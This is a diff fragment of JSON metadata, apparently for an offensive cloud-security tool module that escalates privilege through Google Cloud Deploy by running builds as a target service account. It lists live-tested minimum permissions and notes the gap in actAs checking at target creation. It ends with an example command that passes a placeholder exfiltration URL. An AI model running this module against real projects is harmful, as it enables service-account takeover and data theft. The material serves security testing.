+          "CD SERVICE AGENT PREREQ: The Cloud Deploy service agent (service-{PROJECT_NUMBER}@gcp-sa-clouddeploy.iam.gserviceaccount.com) must have the following 4 permissions at project level: cloudbuild.builds.create, cloudbuild.builds.list, iam.serviceAccounts.actAs, storage.buckets.get. Live-tested via permission subtraction from roles/clouddeploy.serviceAgent (15 perms): all 11 other perms in that role are not required. These 4 are auto-satisfied when the Cloud Deploy API is enabled (the auto-granted roles/clouddeploy.serviceAgent is a superset). Granting only iam.serviceAccounts.actAs directly on TARGET_SA is not sufficient \u2014 the project-level permissions are required.",
           "TARGET SA MIN PERMS: TARGET_SA needs storage.objects.get at minimum for the predeploy Cloud Build job to execute. Without it the job is ABORTED before Cloud Build starts. The full roles/clouddeploy.jobRunner (5 perms) is not required.",
-          "ACTAS TIMING: iam.serviceAccounts.actAs on TARGET_SA is NOT checked at targets.create — a target can be created referencing any SA without actAs. actAs IS required at releases.create; Cloud Deploy returns 'ActAs permissions required to use account <TARGET_SA>' if missing (live-tested)."
+          "ACTAS TIMING: iam.serviceAccounts.actAs on TARGET_SA is NOT checked at targets.create \u2014 a target can be created referencing any SA without actAs. actAs IS required at releases.create; Cloud Deploy returns 'ActAs permissions required to use account <TARGET_SA>' if missing (live-tested)."
         ],
         "example_command": "modules run exploit_clouddeploy_target_as_sa --target-sa {target_sa} --exfil-url https://EXFIL_URL",
         "capability_resource_type": "clouddeployrelease",
